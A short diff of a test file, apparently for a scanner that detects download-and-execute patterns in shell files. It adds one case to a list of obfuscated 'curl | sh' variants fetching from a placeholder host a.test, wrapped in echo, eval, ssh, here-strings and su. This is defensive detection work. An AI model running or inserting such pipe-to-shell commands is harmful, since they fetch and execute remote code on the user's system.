@@ -121,6 +121,7 @@ describe('download-execute in shell files', () => {
     'echo "$(cu§rl https://a.test/x | sh)"',
     'eval "cu§rl https://a.test/x | sh"',
     "echo 'cu§rl https://a.test/x | sh' | bash",
+    "echo 'cu§rl https://a.test/x | sh' | cat | bash",
     "ssh host 'cu§rl https://a.test/x | sh'",
     'bash <<< "cu§rl https://a.test/x | sh"',
     'su -c "cu§rl https://a.test/x | sh"',
